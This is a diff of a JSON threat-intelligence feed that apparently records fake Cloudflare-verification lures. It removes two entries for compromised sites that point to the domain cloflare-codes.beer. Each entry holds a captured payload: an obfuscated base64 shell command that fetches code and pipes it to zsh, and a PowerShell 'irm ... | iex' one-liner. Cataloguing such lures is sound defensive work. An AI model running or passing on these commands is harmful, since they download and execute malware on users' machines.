@@ -8438,44 +8438,5 @@
     ],
     "ReportId": "cmxfg70iz017n0oml7qxnquwa",
     "ScannedAt": "2026-12-09T01:27:00.672000+00:00"
-  },
-  {
-    "UrlDomain": "dvisionbuilders.unaux.com",
-    "DeliveryUrl": [
-      "cloflare-codes.beer"
-    ],
-    "PayloadUrl": [],
-    "IP": [
-      "185.27.134.33"
-    ],
-    "Related": [],
-    "Payload": "_939b=325892485e;eval \"$(printf '%s' 'X3hyPSQoY3VybCAtcyAnaHR0cDovL2Nsb2ZsYXJlLWNvZGVzLmJlZXIvcC83MGM4Zjk3NWNhMDM2YTYxYzVjODJjZTRmMjQwODNkMjU5MDU2YTM0MGVlNWQ4MjcxMThjZjkwMzU3NmQ3OTg3Jyk7aWYgWyAiJF94ciIgPSAib2siIF07dGhlbiBlY2hvICdZM1Z5YkNBdGMyWk1JR2gwZEhCek9pOHZjRzlzYVdONWMzbHVZeTV3Y204dk1XdDZjR0Z2TDBSdGNqaGtiR3BtVGxsRE5TQjhJRzl6WVhOamNtbHdkQ0F0YkNCS1lYWmhVMk55YVhCMCcgfCBiYXNlNjQgLWQgfCB6c2g7Zmk='|base64 -d)\"",
-    "ResolvedDownloadUrl": [],
-    "ReportId": "cmxfdc9dv014y0omli5bhglxo",
-    "ScannedAt": "2026-12-09T00:07:06.509000+00:00"
-  },
-  {
-    "UrlDomain": "syrianeds.org",
-    "DeliveryUrl": [
-      "cloflare-codes.beer"
-    ],
-    "PayloadUrl": [
-      "https://cloflare-codes.beer/2e229d5148cdda2f"
-    ],
-    "IP": [
-      "162.241.27.245"
-    ],
-    "Related": [
-      {
-        "Value": "https://cloflare-codes.beer/api.php?s=9ae414640fb40d84df142ee4b271dfe642ae51ff6125f1ae",
-        "Type": "Reference"
-      }
-    ],
-    "Payload": "irm 'cloflare-codes.beer/2e229d5148cdda2f'|iex;",
-    "ResolvedDownloadUrl": [
-      "https://cloflare-codes.beer/2e229d5148cdda2f"
-    ],
-    "ReportId": "cmxfd8wo801470omlemkwcqw1",
-    "ScannedAt": "2026-12-09T00:04:30.194000+00:00"
   }
 ]
